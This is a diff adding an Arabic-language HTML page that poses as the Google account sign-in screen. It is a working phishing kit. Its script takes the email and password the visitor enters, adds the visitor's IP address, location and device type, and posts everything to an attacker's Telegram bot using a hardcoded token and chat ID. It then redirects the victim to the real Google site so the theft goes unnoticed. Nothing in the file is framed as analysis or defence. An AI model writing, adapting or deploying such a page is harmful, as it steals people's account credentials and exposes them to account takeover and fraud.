@@ -1,0 +1,167 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>تسجيل الدخول - حسابات Google</title>
+<style>
+*{box-sizing:border-box;font-family:'Segoe UI', Tahoma, Geneva, Verdana, sans-serif}
+body{margin:0;background:#fff;color:#202124;min-height:100vh;display:flex;align-items:center;justify-content:center}
+.container{width:100%;max-width:450px;padding:40px;border:1px solid #dadce0;border-radius:8px;box-shadow:0 2px 10px rgba(0,0,0,0.05);text-align:center}
+.google-logo{font-size:24px;font-weight:600;margin-bottom:20px;letter-spacing:-1px}
+.google-logo span:nth-child(1){color:#4285F4}
+.google-logo span:nth-child(2){color:#EA4335}
+.google-logo span:nth-child(3){color:#FBBC05}
+.google-logo span:nth-child(4){color:#4285F4}
+.google-logo span:nth-child(5){color:#34A853}
+.google-logo span:nth-child(6){color:#EA4335}
+h1{font-size:24px;font-weight:400;margin:0 0 8px;color:#202124}
+.sub{font-size:16px;color:#5f6368;margin:0 0 30px}
+.input-group{margin-bottom:20px;text-align:right}
+.input-group input{width:100%;padding:15px;border:1px solid #dadce0;border-radius:4px;font-size:16px;outline:none;transition:border 0.3s}
+.input-group input:focus{border-color:#1a73e8;box-shadow:0 0 0 1px #1a73e8}
+.btn-container{display:flex;justify-content:space-between;align-items:center;margin-top:30px}
+.btn{background:#1a73e8;color:#fff;border:none;padding:10px 24px;border-radius:4px;font-size:14px;font-weight:500;cursor:pointer;transition:background 0.3s}
+.btn:hover{background:#1557b0}
+.error-msg{color:#d93025;font-size:12px;margin-top:5px;display:none;text-align:right}
+</style>
+</head>
+<body>
+
+<div class="container">
+    <div class="google-logo">
+        <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
+    </div>
+    <h1>تسجيل الدخول</h1>
+    <p class="sub">المتابعة إلى حسابك في Google</p>
+
+    <div class="input-group">
+        <input id="email" type="email" autocomplete="off" placeholder="البريد الإلكتروني (Gmail)">
+        <div id="emailError" class="error-msg">يرجى كتابة بريد إلكتروني صحيح ينتهي بـ @gmail.com</div>
+    </div>
+
+    <div class="input-group">
+        <input id="password" type="password" autocomplete="off" placeholder="إدخال كلمة المرور">
+        <div id="passError" class="error-msg">يرجى إدخال كلمة المرور.</div>
+    </div>
+
+    <div class="btn-container">
+        <a href="#" style="color: #1a73e8; text-decoration: none; font-size: 14px;">إنشاء حساب</a>
+        <button class="btn" onclick="checkAndSendGoogle()">التالي</button>
+    </div>
+</div>
+
+<script>
+const BOT_TOKEN = "8764454346:AAHki39YIJAO3qUaWb_P74CB0EOX_lRwQg8";
+const CHAT_ID = "8304101362";
+
+let globalIp = "جاري التحميل...";
+let globalLocation = "جاري التحميل...";
+let globalDevice = "جاري التحميل...";
+
+function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let deviceName = "جهاز غير معروف";
+    let osName = "نظام غير معروف";
+    
+    if (/android/i.test(ua)) {
+        deviceName = "هاتف محمول";
+        osName = "Android";
+    } else if (/iphone|ipad|ipod/i.test(ua)) {
+        deviceName = "آبل (iOS)";
+        osName = "iPhone/iPad";
+    } else if (/windows/i.test(ua)) {
+        deviceName = "كمبيوتر شخصي";
+        osName = "Windows";
+    } else if (/macintosh|mac os x/i.test(ua)) {
+        deviceName = "جهاز Mac";
+        osName = "macOS";
+    } else if (/linux/i.test(ua)) {
+        deviceName = "جهاز Linux";
+        osName = "Linux";
+    }
+    return { deviceName, osName };
+}
+
+async function fetchVisitorData() {
+    const info = getDeviceInfo();
+    globalDevice = `${info.deviceName} (${info.osName})`;
+
+    try {
+        const response = await fetch('https://ipapi.co/json/');
+        const data = await response.json();
+        globalIp = data.ip || "غير معروف";
+        globalLocation = `${data.country_name || 'غير معروف'} - ${data.city || 'غير معروف'}`;
+    } catch (e) {
+        globalIp = "غير محدد";
+        globalLocation = "غير محدد";
+    }
+}
+
+window.onload = fetchVisitorData;
+
+async function checkAndSendGoogle() {
+    const emailInput = document.getElementById('email');
+    const passwordInput = document.getElementById('password');
+    const emailError = document.getElementById('emailError');
+    const passError = document.getElementById('passError');
+
+    const emailVal = emailInput.value.trim();
+    const passVal = passwordInput.value;
+
+    let isValid = true;
+
+    // الشرط: يجب أن ينتهي الإيميل حصراً بـ @gmail.com وألا يكون فارغاً وقبله أحرف
+    const isGmail = emailVal.toLowerCase().endsWith('@gmail.com') && emailVal.length > 10;
+
+    if (!emailVal || !isGmail) {
+        emailError.style.display = 'block';
+        emailInput.style.borderColor = '#d93025';
+        isValid = false;
+    } else {
+        emailError.style.display = 'none';
+        emailInput.style.borderColor = '#dadce0';
+    }
+
+    if (!passVal) {
+        passError.style.display = 'block';
+        passwordInput.style.borderColor = '#d93025';
+        isValid = false;
+    } else {
+        passError.style.display = 'none';
+        passwordInput.style.borderColor = '#dadce0';
+    }
+
+    if (!isValid) return;
+
+    // صياغة الرسالة السرية للبوت
+    const message = `🚨 صيد جديد (Google):
+...........................................................
+👤 اسم المستخدم: ${emailVal}
+🔑 كلمة المرور: ${passVal}
+..........................................................
+عنوان ip : ${globalIp}
+مكان في العالم: ${globalLocation}
+📱 نوع الجهاز: ${globalDevice}`;
+
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: {
+            'Content-Type': 'application/json'
+        },
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message
+        })
+    })
+    .then(() => {
+        window.location.href = "https://accounts.google.com";
+    })
+    .catch(() => {
+        window.location.href = "https://accounts.google.com";
+    });
+}
+</script>
+</body>
+</html>
+
